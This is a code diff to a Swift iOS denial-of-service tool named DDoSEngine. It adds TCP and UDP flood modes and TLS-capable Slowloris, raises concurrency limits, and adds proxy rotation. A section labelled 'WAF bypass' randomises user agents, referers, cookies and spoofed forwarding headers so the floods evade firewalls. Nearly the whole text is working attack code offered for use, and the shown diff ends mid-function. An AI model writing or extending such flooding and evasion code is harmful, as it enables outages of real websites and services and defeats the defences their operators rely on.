@@ -99,7 +99,7 @@ enum ProxyParser {
     }
 }
 
-// MARK: - Proxy health + pool
+// MARK: - Proxy health + pool (per-proxy concurrency limit)
 
 struct ProxyHealth {
     var attempts: Int = 0
@@ -108,6 +108,7 @@ struct ProxyHealth {
     var okEWMA: Double = 0.5
     var consecutiveFails: Int = 0
     var cooldownUntil: Date = .distantPast
+    var inFlight: Int = 0
     var score: Double {
         let base = Swift.max(0.05, Swift.min(1.0, okEWMA))
         let lat = latEWMA > 0 ? Swift.max(0.25, 1.0 - Swift.min(1.0, latEWMA / 4000.0)) : 1.0
@@ -119,13 +120,18 @@ final class ProxyPool {
     private let lock = NSLock()
     private var proxies: [ProxyConfig] = []
     private var health: [String: ProxyHealth] = [:]
+    private let perProxyLimit: Int
+
+    init(perProxyLimit: Int = 8) {
+        self.perProxyLimit = Swift.max(1, perProxyLimit)
+    }
 
     func set(_ list: [ProxyConfig]) {
         lock.lock()
-        proxies = list
-        let ids = Set(list.map { $0.id })
+        proxies = list.filter { !$0.socksAuthUnsupported }
+        let ids = Set(proxies.map { $0.id })
         health = health.filter { ids.contains($0.key) }
-        for p in list where health[p.id] == nil { health[p.id] = ProxyHealth() }
+        for p in proxies where health[p.id] == nil { health[p.id] = ProxyHealth() }
         lock.unlock()
     }
     func clear() { lock.lock(); proxies = []; health = [:]; lock.unlock() }
@@ -139,6 +145,8 @@ final class ProxyPool {
         lock.lock(); defer { lock.unlock() }
         return proxies.compactMap { p in health[p.id].map { (p, $0) } }
     }
+
+    /// Returns nil if no proxy has capacity (all cooling or at per-proxy limit).
     func next() -> ProxyConfig? {
         lock.lock(); defer { lock.unlock() }
         guard !proxies.isEmpty else { return nil }
@@ -148,6 +156,7 @@ final class ProxyPool {
         for p in proxies {
             let h = health[p.id] ?? ProxyHealth()
             if h.cooldownUntil > now { continue }
+            if h.inFlight >= perProxyLimit { continue }
             let w = h.score
             if w <= 0 { continue }
             cands.append((p, w)); total += w
@@ -157,11 +166,19 @@ final class ProxyPool {
         for (p, w) in cands { r -= w; if r <= 0 { return p } }
         return cands.last?.0
     }
+
+    func markInFlight(_ p: ProxyConfig) {
+        lock.lock(); defer { lock.unlock() }
+        var h = health[p.id] ?? ProxyHealth()
+        h.inFlight += 1
+        health[p.id] = h
+    }
     func reportSuccess(_ p: ProxyConfig, latencyMs: Int) {
         lock.lock(); defer { lock.unlock() }
         var h = health[p.id] ?? ProxyHealth()
         h.attempts += 1; h.successes += 1
         h.consecutiveFails = 0
+        h.inFlight = Swift.max(0, h.inFlight - 1)
         h.okEWMA = h.okEWMA * 0.75 + 0.25
         let v = Double(Swift.max(0, latencyMs))
         h.latEWMA = h.latEWMA == 0 ? v : h.latEWMA * 0.7 + v * 0.3
@@ -171,6 +188,7 @@ final class ProxyPool {
         lock.lock(); defer { lock.unlock() }
         var h = health[p.id] ?? ProxyHealth()
         h.attempts += 1; h.consecutiveFails += 1
+        h.inFlight = Swift.max(0, h.inFlight - 1)
         h.okEWMA = h.okEWMA * 0.75
         if hard || h.consecutiveFails >= 3 {
             let cd = Swift.min(60.0, Double(5 * h.consecutiveFails))
@@ -192,7 +210,7 @@ final class ProxyStore: ObservableObject {
         didSet { UserDefaults.standard.set(rawText, forKey: Self.key) }
     }
     private static let key = "proxy.list.raw"
-    let pool = ProxyPool()
+    let pool = ProxyPool(perProxyLimit: 8)
     private var timer: Timer?
 
     init() {
@@ -205,12 +223,13 @@ final class ProxyStore: ObservableObject {
     deinit { timer?.invalidate() }
 
     func reload() {
-        let list = ProxyParser.parseMany(rawText)
-        pool.set(list)
-        socksAuthWarnings = list.filter { $0.socksAuthUnsupported }.count
+        let all = ProxyParser.parseMany(rawText)
+        let valid = all.filter { !$0.socksAuthUnsupported }
+        socksAuthWarnings = all.count - valid.count
+        pool.set(valid)
         refresh()
     }
-    func clear() { rawText = ""; pool.clear(); refresh() }
+    func clear() { rawText = ""; pool.clear(); socksAuthWarnings = 0; refresh() }
     func refresh() {
         count = pool.count
         cooldownCount = pool.cooling
@@ -223,7 +242,11 @@ final class ProxyStore: ObservableObject {
 enum AttackMode: String, CaseIterable, Identifiable {
     case httpFlood = "HTTP Flood"
     case slowloris = "Slowloris"
+    case tcpFlood = "TCP Flood"
+    case udpFlood = "UDP Flood"
     var id: String { rawValue }
+    var needsProxy: Bool { self == .httpFlood || self == .slowloris }
+    var needsURLParsing: Bool { needsProxy }
 }
 
 enum AttackProfile: String, CaseIterable, Identifiable {
@@ -285,9 +308,8 @@ final class ConcurrencyLimiter {
     private var target: Int
     private let maxTarget: Int
     private var inc = 0, dec = 0
-    
-    // max ismi cakismasi giderildi
-    init(initial: Int, maxTarget: Int = 512) {
+
+    init(initial: Int, maxTarget: Int = 2048) {
         self.target = Swift.max(1, Swift.min(initial, maxTarget))
         self.maxTarget = Swift.max(1, maxTarget)
     }
@@ -313,6 +335,7 @@ final class ConcurrencyLimiter {
         }
     }
     var current: Int { lock.lock(); let v = target; lock.unlock(); return v }
+    var activeCount: Int { lock.lock(); let v = active; lock.unlock(); return v }
 }
 
 final class TokenBucket {
@@ -337,10 +360,13 @@ final class TokenBucket {
         if tokens >= 1 { tokens -= 1; return true }
         return false
     }
-    func waitTime() -> TimeInterval {
+    /// Returns nil if token available; otherwise seconds to wait (capped at 5s).
+    func waitTime() -> TimeInterval? {
         lock.lock(); defer { lock.unlock() }
         refill()
-        return tokens >= 1 ? 0 : Swift.min(1.0, (1 - tokens) / rate)
+        guard tokens < 1 else { return nil }
+        let w = (1 - tokens) / rate
+        return Swift.min(5.0, Swift.max(0.001, w))
     }
 }
 
@@ -371,16 +397,90 @@ final class TimeSeries {
     func clear() { lock.lock(); points.removeAll(); lock.unlock() }
 }
 
+// MARK: - Random pools (WAF bypass)
+
 enum RandomUA {
+    static let pool: [String] = {
+        var base = [
+            "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1",
+            "Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6 Mobile/15E148 Safari/604.1",
+            "Mozilla/5.0 (iPad; CPU OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_0) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15",
+            "Mozilla/5.0 (Macintosh; Intel Mac OS X 13_5) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6 Safari/605.1.15",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/123.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:124.0) Gecko/20100101 Firefox/124.0",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:123.0) Gecko/20100101 Firefox/123.0",
+            "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36 Edg/124.0.0.0",
+            "Mozilla/5.0 (X11; Linux x86_64; rv:124.0) Gecko/20100101 Firefox/124.0",
+            "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Safari/537.36",
+            "Mozilla/5.0 (Linux; Android 14; Pixel 8) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36",
+            "Mozilla/5.0 (Linux; Android 13; SM-S918B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36",
+            "Mozilla/5.0 (Linux; Android 14; SM-S928B) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0.0.0 Mobile Safari/537.36",
+            "curl/8.6.0", "curl/8.5.0", "curl/8.4.0",
+            "python-requests/2.31.0", "python-requests/2.32.0",
+            "Go-http-client/1.1", "Go-http-client/2.0",
+            "Wget/1.21.4"
+        ]
+        for major in 118...124 {
+            for patch in [0, 50, 100, 150, 200] {
+                base.append("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/\(major).0.\(patch * 10).0 Safari/537.36")
+            }
+        }
+        return base
+    }()
+    static func next() -> String { pool.randomElement() ?? pool[0] }
+}
+
+enum RandomAccept {
     static let pool = [
-        "Mozilla/5.0 (iPhone; CPU iPhone OS 17_0 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Mobile/15E148 Safari/604.1",
-        "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Safari/537.36",
-        "Mozilla/5.0 (Macintosh; Intel Mac OS X 14_0) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15",
-        "Mozilla/5.0 (Linux; Android 14; Pixel 8) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/124.0 Mobile Safari/537.36",
-        "curl/8.6.0", "python-requests/2.31.0",
-        "Mozilla/5.0 (X11; Linux x86_64; rv:124.0) Gecko/20100101 Firefox/124.0"
+        "text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8",
+        "text/html,application/xhtml+xml,application/xml;q=0.9,image/webp,*/*;q=0.8",
+        "application/json, text/plain, */*",
+        "*/*"
     ]
     static func next() -> String { pool.randomElement() ?? pool[0] }
+}
+
+enum RandomLang {
+    static let pool = [
+        "tr-TR,tr;q=0.9,en;q=0.8",
+        "en-US,en;q=0.9",
+        "en-GB,en;q=0.9,tr;q=0.8",
+        "de-DE,de;q=0.9,en;q=0.8",
+        "fr-FR,fr;q=0.9,en;q=0.8"
+    ]
+    static func next() -> String { pool.randomElement() ?? pool[0] }
+}
+
+enum RandomReferer {
+    static let pool = [
+        "https://www.google.com/", "https://www.google.com.tr/",
+        "https://www.bing.com/", "https://duckduckgo.com/",
+        "https://twitter.com/", "https://x.com/",
+        "https://www.facebook.com/", "https://www.instagram.com/",
+        "https://www.reddit.com/", "https://news.ycombinator.com/",
+        "https://github.com/", "https://stackoverflow.com/"
+    ]
+    static func next() -> String { pool.randomElement() ?? pool[0] }
+}
+
+enum RandomSecCHUA {
+    static let pool = [
+        "\"Chromium\";v=\"124\", \"Google Chrome\";v=\"124\", \"Not-A.Brand\";v=\"99\"",
+        "\"Chromium\";v=\"123\", \"Not.A/Brand\";v=\"24\", \"Google Chrome\";v=\"123\"",
+        "\"Chromium\";v=\"122\", \"Not(A:Brand\";v=\"24\", \"Google Chrome\";v=\"122\"",
+        "\"Microsoft Edge\";v=\"124\", \"Chromium\";v=\"124\", \"Not-A.Brand\";v=\"99\""
+    ]
+    static func next() -> String { pool.randomElement() ?? pool[0] }
+}
+
+enum RandomCookie {
+    static func next() -> String {
+        let sid = UUID().uuidString.replacingOccurrences(of: "-", with: "")
+        let rand = Int.random(in: 100000...999999)
+        return "session=\(sid); _ga=GA1.2.\(rand).\(Int(Date().timeIntervalSince1970)); _gid=GA1.2.\(rand)"
+    }
 }
 
 enum RandomIPS {
@@ -389,7 +489,7 @@ enum RandomIPS {
     }
 }
 
-// MARK: - Session delegate
+// MARK: - Session delegate (race-safe)
 
 final class ProxySessionDelegate: NSObject, URLSessionDataDelegate {
     let credUser: String?
@@ -465,14 +565,18 @@ final class ProxySessionDelegate: NSObject, URLSessionDataDelegate {
     }
 }
 
-// MARK: - Session cache
+// MARK: - Session cache (cap aligned with worker count)
 
 final class SessionCache {
     private let lock = NSLock()
     private var cache: [String: URLSession] = [:]
     private var order: [String] = []
-    private let cap: Int
-    init(cap: Int = 64) { self.cap = cap }
+    private var cap: Int
+    init(cap: Int = 512) { self.cap = cap }
+
+    func setCap(_ newCap: Int) {
+        lock.lock(); cap = Swift.max(1, newCap); lock.unlock()
+    }
 
     func session(for key: String, build: () -> URLSession) -> URLSession {
         lock.lock()
@@ -494,6 +598,7 @@ final class SessionCache {
         evicted?.invalidateAndCancel()
         return s
     }
+
     func invalidateAll() {
         lock.lock()
         let all = Array(cache.values); cache.removeAll(); order.removeAll()
@@ -572,6 +677,12 @@ struct AttackPreset: Codable, Identifiable, Hashable {
     var slowCount: Double
     var slowKeepAlive: Double
     var autoRecoveryOn: Bool
+    // New modes (optional for backward compat)
+    var tcpPort: Double? = nil
+    var tcpPayloadSize: Double? = nil
+    var udpPort: Double? = nil
+    var udpPayloadSize: Double? = nil
+    var udpPPS: Double? = nil
 }
 
 final class PresetStore {
@@ -592,6 +703,7 @@ enum Preflight {
         var req = URLRequest(url: url)
         req.httpMethod = "HEAD"
         req.timeoutInterval = timeout
+        req.assumesHTTP3Capable = true
         let cfg = URLSessionConfiguration.ephemeral
         cfg.timeoutIntervalForRequest = timeout
         cfg.waitsForConnectivity = false
@@ -603,13 +715,12 @@ enum Preflight {
             let ms = Int(Date().timeIntervalSince(t0) * 1000)
             let http = resp as? HTTPURLResponse
             let h = (http?.allHeaderFields as? [String: String]) ?? [:]
-            // duplicate key crash riski giderildi
             let lower = Dictionary(h.map { ($0.key.lowercased(), $0.value) },
                                    uniquingKeysWith: { first, _ in first })
             let server = lower["server"]
             let cdn = detectCDN(lower)
             return PreflightInfo(status: http?.statusCode, server: server, cdn: cdn,
-                                 httpVersion: nil, totalMs: ms, error: nil)
+                                 httpVersion: lower["alt-svc"], totalMs: ms, error: nil)
         } catch {
             return PreflightInfo(status: nil, server: nil, cdn: nil, httpVersion: nil,
                                  totalMs: Int(Date().timeIntervalSince(t0) * 1000),
@@ -629,7 +740,7 @@ enum Preflight {
     }
 }
 
-// MARK: - Slowloris
+// MARK: - Slowloris (TLS destekli)
 
 final class SlowlorisEngine {
     private let lock = NSLock()
@@ -640,11 +751,11 @@ final class SlowlorisEngine {
     var connectionCount: Int { lock.lock(); let c = connections.count; lock.unlock(); return c }
 
     func start(host: String, port: UInt16, count: Int, keepAlive: TimeInterval,
-               deadline: Date) {
+               deadline: Date, tls: Bool) {
         active = true
         for _ in 0..<count {
             if !active { break }
-            openOne(host: host, port: port, keepAlive: keepAlive, deadline: deadline)
+            openOne(host: host, port: port, keepAlive: keepAlive, deadline: deadline, tls: tls)
         }
     }
     func stop() {
@@ -655,9 +766,24 @@ final class SlowlorisEngine {
         lock.unlock()
         all.forEach { $0.cancel() }
     }
-    private func openOne(host: String, port: UInt16, keepAlive: TimeInterval, deadline: Date) {
+    private func makeParams(tls: Bool) -> NWParameters {
+        if tls {
+            let tlsOpt = NWProtocolTLS.Options()
+            let tcpOpt = NWProtocolTCP.Options()
+            tcpOpt.noDelay = true
+            tcpOpt.connectionTimeout = 30
+            return NWParameters(tls: tlsOpt, tcp: tcpOpt)
+        } else {
+            let tcpOpt = NWProtocolTCP.Options()
+            tcpOpt.noDelay = true
+            tcpOpt.connectionTimeout = 30
+            return NWParameters(tls: nil, tcp: tcpOpt)
+        }
+    }
+    private func openOne(host: String, port: UInt16, keepAlive: TimeInterval,
+                         deadline: Date, tls: Bool) {
         guard let p = NWEndpoint.Port(rawValue: port) else { return }
-        let conn = NWConnection(host: NWEndpoint.Host(host), port: p, using: .tcp)
+        let conn = NWConnection(host: NWEndpoint.Host(host), port: p, using: makeParams(tls: tls))
         let id = UUID()
         lock.lock(); connections[id] = conn; lock.unlock()
         conn.stateUpdateHandler = { [weak self] state in
@@ -682,7 +808,8 @@ final class SlowlorisEngine {
         let req = "GET /\(UUID().uuidString.prefix(10)) HTTP/1.1\r\n" +
                   "Host: \(host)\r\n" +
                   "User-Agent: \(RandomUA.next())\r\n" +
-                  "Accept: */*\r\n" +
+                  "Accept: \(RandomAccept.next())\r\n" +
+                  "Accept-Language: \(RandomLang.next())\r\n" +
                   "X-Forwarded-For: \(RandomIPS.next())\r\n"
         conn.send(content: req.data(using: .utf8), completion: .contentProcessed { [weak self] err in
             guard let self, err == nil, self.active else { return }
@@ -781,9 +908,9 @@ final class AttackContext {
             if let err { errorsC[err, default: 0] += 1 }
             recentTotal += 1
             if ok { recentOK += 1 }
-            if autoRecovery, recentTotal >= 500 {
+            if autoRecovery, recentTotal >= 1000 {
                 let rate = Double(recentOK) / Double(recentTotal)
-                if rate >= 0.9 { triggerStop = true }
+                if rate >= 0.95 { triggerStop = true }
                 recentOK = 0; recentTotal = 0
             }
         }
@@ -805,6 +932,7 @@ final class DDoSEngine: ObservableObject {
     @Published private(set) var series: [(Date, Double, Double)] = []
     @Published private(set) var slowlorisActive: Int = 0
     @Published private(set) var warmupPhase: Bool = false
+    @Published private(set) var activeConnections: Int = 0
 
     private var workers: [Task<Void, Never>] = []
     private var ticker: Task<Void, Never>?
@@ -819,6 +947,8 @@ final class DDoSEngine: ObservableObject {
     private var primaryTarget = ""
     private var startedAt = Date()
     private var idlePrev = false
+    private var tcpEngine: TCPFloodEngine?
+    private var udpEngine: UDPFloodEngine?
 
     func attach(store: ProxyStore) { self.store = store }
     func setPublishLogs(_ v: Bool) { publishLogs = v; if v { logs = logRing.snapshot() } }
@@ -845,6 +975,11 @@ final class DDoSEngine: ObservableObject {
         var pathWordlist: [String] = []
         var slowlorisCount: Int = 200
         var slowlorisKeepAlive: TimeInterval = 10
+        var tcpPort: UInt16 = 80
+        var tcpPayloadSize: Int = 64
+        var udpPort: UInt16 = 53
+        var udpPayloadSize: Int = 512
+        var udpPPS: Double = 0
     }
 
     func start(options o: Options) {
@@ -863,9 +998,14 @@ final class DDoSEngine: ObservableObject {
         idlePrev = UIApplication.shared.isIdleTimerDisabled
         UIApplication.shared.isIdleTimerDisabled = true
 
-        if o.mode == .slowloris {
+        switch o.mode {
+        case .slowloris:
             startSlowloris(o: o)
-        } else {
+        case .tcpFlood:
+            startTCP(o: o)
+        case .udpFlood:
+            startUDP(o: o)
+        case .httpFlood:
             startFlood(o: o)
         }
 
@@ -885,10 +1025,10 @@ final class DDoSEngine: ObservableObject {
 
     private func startFlood(o: Options) {
         let limiter = ConcurrencyLimiter(initial: Swift.max(1, o.concurrency),
-                                         maxTarget: Swift.max(1, o.concurrency))
+                                         maxTarget: 2048)
         if o.warmupSeconds > 0 { limiter.setTarget(1) }
         let bucket = o.rateLimitRPS > 0 ? TokenBucket(rate: o.rateLimitRPS) : nil
-        let sc = SessionCache(cap: 64)
+        let sc = SessionCache(cap: 512)
         let deadline = Date().addingTimeInterval(Swift.min(Swift.max(o.duration, 1.0), 3600.0))
         let warmupUntil = Date().addingTimeInterval(Swift.max(0.0, o.warmupSeconds))
 
@@ -901,9 +1041,10 @@ final class DDoSEngine: ObservableObject {
         cfg.httpShouldSetCookies = false
         cfg.httpCookieAcceptPolicy = .never
         cfg.waitsForConnectivity = false
-        cfg.httpMaximumConnectionsPerHost = 64
+        cfg.httpMaximumConnectionsPerHost = 512
         cfg.httpShouldUsePipelining = true
         cfg.httpAdditionalHeaders = o.headers
+        cfg.tlsMinimumSupportedProtocolVersion = .TLSv12
 
         let pool = store?.pool ?? ProxyPool()
         let paths = o.pathWordlist.isEmpty ? ["/"] : o.pathWordlist
@@ -929,10 +1070,13 @@ final class DDoSEngine: ObservableObject {
         let bodyData = allowBody ? o.body : nil
         let headers = o.headers
 
-        for _ in 0..<Swift.max(1, o.concurrency) {
+        // Fan-out: dispatcher pulls limiter slot, then hands off to a detached task.
+        // Worker count is independent of concurrency; limiter is the only gate.
+        let dispatcherCount = Swift.max(64, Swift.min(o.concurrency * 2, 1024))
+        for _ in 0..<dispatcherCount {
             let t = Task.detached(priority: .high) { [ctx] in
-                await DDoSEngine.workerLoop(ctx: ctx, method: method,
-                                            headers: headers, body: bodyData)
+                await DDoSEngine.dispatcherLoop(ctx: ctx, method: method,
+                                                headers: headers, body: bodyData)
             }
             workers.append(t)
         }
@@ -941,7 +1085,8 @@ final class DDoSEngine: ObservableObject {
     private func startSlowloris(o: Options) {
         guard let target = o.targets.first,
               let host = target.host else { return }
-        let defaultPort = target.scheme == "https" ? 443 : 80
+        let isTLS = target.scheme?.lowercased() == "https"
+        let defaultPort = isTLS ? 443 : 80
         let rawPort = target.port ?? defaultPort
         let port: UInt16 = (rawPort >= 1 && rawPort <= 65535) ? UInt16(rawPort) : UInt16(defaultPort)
         let sl = SlowlorisEngine()
@@ -950,7 +1095,57 @@ final class DDoSEngine: ObservableObject {
         let keep = Swift.max(1.0, o.slowlorisKeepAlive)
         sl.start(host: host, port: port,
                  count: Swift.max(1, Swift.min(o.slowlorisCount, 2000)),
-                 keepAlive: keep, deadline: deadline)
+                 keepAlive: keep, deadline: deadline, tls: isTLS)
+    }
+
+    private func startTCP(o: Options) {
+        guard let target = o.targets.first, let host = target.host else { return }
+        let engine = TCPFloodEngine()
+        tcpEngine = engine
+        let deadline = Date().addingTimeInterval(Swift.min(Swift.max(o.duration, 1.0), 3600.0))
+        engine.start(
+            host: host,
+            port: o.tcpPort,
+            concurrency: Swift.max(1, Swift.min(o.concurrency, 2048)),
+            payloadSize: Swift.max(1, Swift.min(o.tcpPayloadSize, 65535)),
+            deadline: deadline,
+            limiter: nil,
+            logRing: logRing,
+            latency: latency,
+            onRecord: { [weak self] ok, bytes, ms, err in
+                Task { @MainActor in
+                    self?.handleRawRecord(ok: ok, bytes: bytes, ms: ms, err: err)
+                }
+            })
+    }
+
+    private func startUDP(o: Options) {
+        guard let target = o.targets.first, let host = target.host else { return }
+        let engine = UDPFloodEngine()
+        udpEngine = engine
+        let deadline = Date().addingTimeInterval(Swift.min(Swift.max(o.duration, 1.0), 3600.0))
+        engine.start(
+            host: host,
+            port: o.udpPort,
+            concurrency: Swift.max(1, Swift.min(o.concurrency, 2048)),
+            payloadSize: Swift.max(1, Swift.min(o.udpPayloadSize, 65000)),
+            pps: o.udpPPS,
+            deadline: deadline,
+            logRing: logRing,
+            latency: latency,
+            onRecord: { [weak self] ok, bytes, ms, err in
+                Task { @MainActor in
+                    self?.handleRawRecord(ok: ok, bytes: bytes, ms: ms, err: err)
+                }
+            })
+    }
+
+    private func handleRawRecord(ok: Bool, bytes: Int, ms: Int, err: DDoSErrorKind?) {
+        ctx?.record(
+            LogEntry(ts: Date(), method: mode == .tcpFlood ? "TCP" : "UDP",
+                     path: primaryTarget, proxy: "-", status: ok ? 200 : 0,
+                     ms: ms, bytes: bytes, error: err?.rawValue, httpVersion: nil),
+            ok: ok, bytes: bytes, ms: ms, err: err)
     }
 
     func stop() { finish() }
@@ -963,6 +1158,8 @@ final class DDoSEngine: ObservableObject {
         workers.removeAll()
         ticker?.cancel(); ticker = nil
         slowloris?.stop(); slowloris = nil
+        tcpEngine?.stop(); tcpEngine = nil
+        udpEngine?.stop(); udpEngine = nil
         warmupPhase = false
         UIApplication.shared.isIdleTimerDisabled = idlePrev
         ctx?.sessionCache.invalidateAll()
@@ -979,7 +1176,7 @@ final class DDoSEngine: ObservableObject {
             n.rps = Double(snap.sent) / elapsed
             n.p50 = pct.p50; n.p95 = pct.p95; n.p99 = pct.p99
             n.avgLatencyMs = pct.avg
-            n.currentConcurrency = ctx.limiter.current
+            n.currentConcurrency = ctx.limiter.activeCount
             stats = n
             errors = snap.errors
 
@@ -1001,6 +1198,14 @@ final class DDoSEngine: ObservableObject {
         if let sl = slowloris {
             slowlorisActive = sl.connectionCount
             stats.currentConcurrency = sl.connectionCount
+        }
+        if let tcp = tcpEngine {
+            activeConnections = tcp.activeCount
+            stats.currentConcurrency = tcp.activeCount
+        }
+        if let udp = udpEngine {
+            activeConnections = udp.activeCount
+            stats.currentConcurrency = udp.activeCount
         }
         if publishLogs { logs = logRing.snapshot() }
     }
@@ -1033,42 +1238,63 @@ final class DDoSEngine: ObservableObject {
         }
     }
 
-    // MARK: worker
+    // MARK: Dispatcher + worker
 
-    private nonisolated static func workerLoop(ctx: AttackContext,
-                                               method: String,
-                                               headers: [String: String],
-                                               body: Data?) async {
+    /// Dispatcher only acquires a limiter slot and hands off the request to a detached
+    /// task. This keeps the limiter target saturated regardless of dispatcher count.
+    private nonisolated static func dispatcherLoop(ctx: AttackContext,
+                                                   method: String,
+                                                   headers: [String: String],
+                                                   body: Data?) async {
+        var stickyProxy: ProxyConfig? = nil
+        var stickyUses = 0
+        let stickyLimit = 15
+
         while !Task.isCancelled && Date() < ctx.deadline {
             if let b = ctx.bucket {
-                if !b.tryTake() {
-                    let wait = Swift.max(0.001, Swift.min(1.0, b.waitTime()))
+                if let wait = b.waitTime() {
                     try? await Task.sleep(nanoseconds: UInt64(wait * 1_000_000_000))
                     continue
                 }
             }
             guard ctx.limiter.tryAcquire() else {
-                try? await Task.sleep(nanoseconds: 15_000_000)
+                try? await Task.sleep(nanoseconds: 5_000_000)
                 continue
             }
 
             guard let baseURL = ctx.targets.randomElement() else {
                 ctx.limiter.release(); continue
             }
-            let proxy = ctx.pool.next()
-            let key = proxy?.display ?? "direct"
+
+            if stickyProxy == nil || stickyUses >= stickyLimit {
+                stickyProxy = ctx.pool.next()
+                stickyUses = 0
+            }
+            let proxy = stickyProxy
+            if let proxy { ctx.pool.markInFlight(proxy) }
+            stickyUses += 1
+
+            let key = (proxy?.display ?? "direct") + "|" + (ctx.skipBody ? "s" : "f")
             let chosenMethod: String
             if !ctx.rotateMethods.isEmpty {
                 chosenMethod = ctx.rotateMethods.randomElement() ?? method
             } else { chosenMethod = method }
 
             var h = headers
-            h["User-Agent"] = h["User-Agent"] ?? RandomUA.next()
+            if h["User-Agent"] == nil { h["User-Agent"] = RandomUA.next() }
             if ctx.randomizeHeaders, let host = baseURL.host {
                 h["X-Forwarded-For"] = RandomIPS.next()
                 h["X-Real-IP"] = RandomIPS.next()
                 h["X-Forwarded-Host"] = host
-                h["Referer"] = "https://\(host)/"
+                h["Referer"] = RandomReferer.next()
+                h["Accept"] = RandomAccept.next()
+                h["Accept-Language"] = RandomLang.next()
+                h["Sec-CH-UA"] = RandomSecCHUA.next()
+                h["Sec-CH-UA-Mobile"] = "?1"
+                h["Sec-CH-UA-Platform"] = "\"iOS\""
+                h["DNT"] = "1"
+                h["Cookie"] = RandomCookie.next()
+                h["Connection"] = "keep-alive"
             }
 
             var comps = URLComponents(url: baseURL, resolvingAgainstBaseURL: false) ?? URLComponents()
@@ -1082,13 +1308,15 @@ final class DDoSEngine: ObservableObject {
                 comps.queryItems = items
             }
             guard let finalURL = comps.url else {
+                if let proxy { ctx.pool.reportFailure(proxy, hard: false) }
                 ctx.limiter.release(); continue
             }
 
             var req = URLRequest(url: finalURL)
             req.httpMethod = chosenMethod
             req.httpBody = body
-            req.assumesHTTP3Capable = false
+            req.assumesHTTP3Capable = true
+            req.timeoutInterval = 12
             for (k, v) in h { req.setValue(v, forHTTPHeaderField: k) }
             req.setValue("no-store", forHTTPHeaderField: "Cache-Control")
 
@@ -1103,79 +1331,94 @@ final class DDoSEngine: ObservableObject {
                 return URLSession(configuration: c, delegate: delegate, delegateQueue: nil)
             }
 
-            var attempt = 0
-            var finalCode = 0
-            var finalBytes = 0
-            var finalMs = 0
-            var finalErr: DDoSErrorKind?
-            var finalVersion: String?
-            let t0 = Date()
-            var cancelled = false
-
-            while attempt <= ctx.retryMax {
-                if Task.isCancelled { cancelled = true; break }
-                do {
-                    let result = try await execute(req: req, session: session)
-                    let ms = Int(Date().timeIntervalSince(t0) * 1000)
-                    let code = result.response?.statusCode ?? 0
-                    finalCode = code; finalBytes = result.bytes; finalMs = ms
-                    finalVersion = result.httpVersion
-                    if (200...399).contains(code) {
-                        finalErr = nil
-                        break
-                    } else if code == 429 {
-                        finalErr = .http429
-                        let retry = parseRetryAfter(result.response)
-                        if attempt < ctx.retryMax {
-                            let wait = Swift.min(retry ?? 0.5, 5.0)
-                            try? await Task.sleep(nanoseconds: UInt64(wait * 1_000_000_000))
-                        }
-                    } else if code >= 500 {
-                        finalErr = .http5xx
-                        if attempt < ctx.retryMax {
-                            let backoff = pow(2.0, Double(attempt)) * 0.1
-                            try? await Task.sleep(nanoseconds: UInt64(Swift.min(backoff, 2.0) * 1_000_000_000))
-                        }
-                    } else if code >= 400 {
-                        finalErr = .http4xx
-                        break
-                    } else {
-                        finalErr = .other
-                        break
-                    }
-                } catch {
-                    if Task.isCancelled { cancelled = true; break }
-                    let ms = Int(Date().timeIntervalSince(t0) * 1000)
-                    finalMs = ms; finalCode = 0; finalBytes = 0
-                    finalErr = classify(error)
-                    if attempt < ctx.retryMax {
-                        let backoff = pow(2.0, Double(attempt)) * 0.1
-                        try? await Task.sleep(nanoseconds: UInt64(Swift.min(backoff, 2.0) * 1_000_000_000))
-                    }
-                }
-                attempt += 1
+            // Hand off the actual request; dispatcher immediately loops for the next slot.
+            Task.detached(priority: .high) {
+                await executeOne(ctx: ctx, req: req, session: session,
+                                 proxy: proxy, key: key,
+                                 method: chosenMethod, url: finalURL)
             }
-
-            ctx.limiter.release()
-            if cancelled { return }
-
-            let ok = finalErr == nil && (200...399).contains(finalCode)
-            if ok {
-                if let proxy { ctx.pool.reportSuccess(proxy, latencyMs: finalMs) }
-                if ctx.useAdaptive { ctx.limiter.report(success: true) }
-            } else {
-                if let proxy {
-                    let hard = (finalErr == .proxy || finalErr == .timeout || finalErr == .refused)
-                    ctx.pool.reportFailure(proxy, hard: hard)
-                }
-                if ctx.useAdaptive { ctx.limiter.report(success: false) }
-            }
-            ctx.record(LogEntry(ts: Date(), method: chosenMethod,
-                                path: finalURL.path, proxy: key,
-                                status: finalCode, ms: finalMs, bytes: finalBytes,
